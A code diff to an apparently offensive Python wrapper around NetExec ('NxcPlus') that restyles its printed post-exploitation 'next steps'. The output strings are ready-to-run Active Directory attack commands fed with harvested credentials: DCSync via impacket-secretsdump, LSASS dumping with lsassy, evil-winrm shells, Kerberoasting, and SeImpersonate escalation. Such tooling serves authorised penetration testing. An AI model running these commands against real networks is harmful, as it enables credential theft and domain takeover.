@@ -989,18 +989,20 @@ def _title(title: str, sub: str = "") -> None:
 
 
 def _lead(n: int, text: str) -> None:
-    """A numbered NEXT STEPS lead."""
-    print(f"\n  {BOLD}{n}{RESET}  {BOLD}{text}{RESET}")
+    """A numbered NEXT STEPS lead: the number in the section colour, the
+    sentence bold, a blank line before it."""
+    print(f"\n  {CYAN}{BOLD}{n}{RESET}  {BOLD}{text}{RESET}")
 
 
-def _cmd(text: str) -> None:
-    """A command under a lead: copy-ready, one per line."""
-    print(f"       {text}")
-
-
-def _why(text: str) -> None:
-    """A note under a lead: dim, never shaped like a command."""
-    print(f"       {DIM}{text}{RESET}")
+def _step(label: str, cmd: str | None = None) -> None:
+    """One step under a lead, in the house scheme the host blocks use: an
+    orange '# label' line, the command plain beneath it, copy-ready, and a
+    blank line after so steps read apart. A label with no command is a
+    note."""
+    print(f"\n     {ORANGE}# {label}{RESET}")
+    if cmd:
+        for ln in cmd.split("\n"):
+            print(f"       {ln}")
 
 
 _FACT_RE = re.compile(r"\s*\((name|domain|signing|SMBv1|Null Auth|NTLM):\s*([^)]*)\)", re.I)
@@ -3455,9 +3457,9 @@ class NxcPlus:
         if hidden and not self.verbose:
             print(f"  {DIM}{hidden} cred x host x scope combination(s) landed nothing (-v lists them){RESET}")
         print()
-        print(f"  {DIM}admin{RESET} Pwn3d! on SMB/WMI/MSSQL   {DIM}shell{RESET} WinRM/RDP code-exec, not admin   "
-              f"{DIM}ok{RESET} valid login   {DIM}ok*{RESET} valid, logon type denied   "
-              f"{DIM}·{RESET} refused   {DIM}–{RESET} port not open   {DIM}t/o{RESET} timeout")
+        print(f"  {BOLD}{GREEN}admin{RESET} {DIM}Pwn3d! on SMB/WMI/MSSQL{RESET}    {BOLD}{CYAN}shell{RESET} {DIM}WinRM/RDP code-exec, not admin{RESET}    "
+              f"{GREEN}ok{RESET} {DIM}valid login{RESET}    {CYAN}ok*{RESET} {DIM}valid, logon type denied{RESET}")
+        print(f"  {DIM}·  refused      –  port not open      t/o  timeout      guest / disab / lock / expire  account state{RESET}")
         print()
 
     @staticmethod
@@ -3576,26 +3578,27 @@ class NxcPlus:
             host, ci, la, p = dc_admin; cred = self.creds[ci]
             hn = meta[host]["hostname"] or host
             n += 1; _lead(n, f"ADMIN on the DC ({hn}) as {cred.user} over {p.upper()} — DCSync the domain, done")
-            _cmd(f"impacket-secretsdump {self._impacket_target(cred, host)} -just-dc")
-            _why("every hash: krbtgt, Administrator, all users")
+            _step("dump every hash: krbtgt, Administrator, all users",
+                  f"impacket-secretsdump {self._impacket_target(cred, host)} -just-dc")
             any_lead = True
 
         if mssql_admin:
             host, ci, la, p = mssql_admin; cred = self.creds[ci]
             hn = meta[host]["hostname"] or host
             n += 1; _lead(n, f"MSSQL sysadmin on {hn} as {cred.user} — xp_cmdshell runs as the SQL service account")
-            _cmd(f"nxc mssql {host} {self._nxc_creds_str(cred, la)} -x 'whoami /priv'")
-            _why("SeImpersonate → GodPotato / PrintSpoofer → SYSTEM; then dump creds and re-run --matrix")
+            _step("who the SQL service account is, and its privileges",
+                  f"nxc mssql {host} {self._nxc_creds_str(cred, la)} -x 'whoami /priv'")
+            _step("SeImpersonate → GodPotato / PrintSpoofer → SYSTEM; then dump creds and re-run --matrix")
             any_lead = True
 
         if host_admin:
             host, ci, la, p = host_admin; cred = self.creds[ci]
             hn = meta[host]["hostname"] or host
             n += 1; _lead(n, f"ADMIN on {hn} as {cred.user} over {p.upper()} — dump it, add everything to the ledger, re-run --matrix")
-            _cmd(f"impacket-secretsdump {self._impacket_target(cred, host)}")
-            _why("SAM and LSA secrets: cached DCC2, autologon, service account passwords")
-            _cmd(f"nxc smb {host} {self._nxc_creds_str(cred, la)} -M lsassy")
-            _why("LSASS: logged-on domain creds and tickets · also C:\\windows.old for an old SAM")
+            _step("SAM and LSA secrets: cached DCC2, autologon, service account passwords",
+                  f"impacket-secretsdump {self._impacket_target(cred, host)}")
+            _step("LSASS: logged-on domain creds and tickets (also C:\\windows.old for an old SAM)",
+                  f"nxc smb {host} {self._nxc_creds_str(cred, la)} -M lsassy")
             any_lead = True
 
         if shell_any:
@@ -3604,9 +3607,9 @@ class NxcPlus:
             _flag, val = self._cred_flag(cred)
             ewflag = "-H" if cred.is_hash else "-p"
             n += 1; _lead(n, f"Shell on {hn} as {cred.user} over {p.upper()} — a foothold, not admin: escalate there")
-            _cmd(f"evil-winrm -i {host} -u {cred.user} {ewflag} '{val}'")
-            _cmd("whoami /priv")
-            _why("SeImpersonate → GodPotato / PrintSpoofer → SYSTEM; else winPEAS, services, scheduled tasks, autologon, C:\\ for creds")
+            _step("get on", f"evil-winrm -i {host} -u {cred.user} {ewflag} '{val}'")
+            _step("SeImpersonate → GodPotato / PrintSpoofer → SYSTEM; else winPEAS, services, scheduled tasks, autologon, C:\\ for creds",
+                  "whoami /priv")
             any_lead = True
         if valid_dom:
             host, ci, la, p = valid_dom; cred = self.creds[ci]
@@ -3615,19 +3618,21 @@ class NxcPlus:
             skew = self._dc_skew(dc)
             ft = faketime_prefix(skew)
             if ft:
-                _why(f"DC clock {skew:+d}s from this box: Kerberos lines carry faketime (or dctime {dc} <cmd>). Never move the system clock.")
+                clock = f"kerberoast · DC clock {skew:+d}s from this box: faketime carried (or dctime {dc} <cmd>) · never move the system clock"
             elif skew is not None:
-                _why(f"DC clock within {abs(skew)}s: no faketime needed")
+                clock = f"kerberoast · DC clock within {abs(skew)}s, no faketime needed"
+            else:
+                clock = "kerberoast · on KRB_AP_ERR_SKEW run it under dctime <DC> <cmd>"
             dom = f"{self.domain}/" if self.domain else ""
             _f, val = self._cred_flag(cred)
             roast_cred = (f"'{dom}{cred.user}' -k" if cred.is_kerberos
                           else f"'{dom}{cred.user}:{val}'" if not cred.is_hash
                           else f"'{dom}{cred.user}' -hashes :{val}")
-            _cmd(f"{ft}impacket-GetUserSPNs {roast_cred} -dc-ip {dc} -request")
-            _cmd(f"nxc ldap {dc} {self._nxc_creds_str(cred, False)} --bloodhound -c all --dns-server {dc}")
-            _why("mark every valid user owned, run shortest-path-from-owned")
-            _cmd(f"nxc smb {dc} {self._nxc_creds_str(cred, False)} -M spider_plus")
-            _why("SYSVOL and the shares as this user: GPP, scripts, configs")
+            _step(clock, f"{ft}impacket-GetUserSPNs {roast_cred} -dc-ip {dc} -request")
+            _step("BloodHound: mark every valid user owned, run shortest-path-from-owned",
+                  f"nxc ldap {dc} {self._nxc_creds_str(cred, False)} --bloodhound -c all --dns-server {dc}")
+            _step("SYSVOL and the shares as this user: GPP, scripts, configs",
+                  f"nxc smb {dc} {self._nxc_creds_str(cred, False)} -M spider_plus")
             any_lead = True
         if valid_loc and not (shell_any or valid_dom):
             host, ci, la, p = valid_loc; cred = self.creds[ci]
@@ -3678,7 +3683,7 @@ class NxcPlus:
             shown = ", ".join(groups[:8]) + (" ..." if len(groups) > 8 else "")
             print_info(marker, f"{cred.user}: {text}")
             if groups:
-                _why(f"groups  {shown}" + (f"   adminCount={ac}" if ac is not None else ""))
+                print(f"     {DIM}groups  {shown}" + (f"   adminCount={ac}" if ac is not None else "") + f"{RESET}")
         print()
 
     def _discover_live(self, targets: list[str]) -> dict[str, list[str]]:
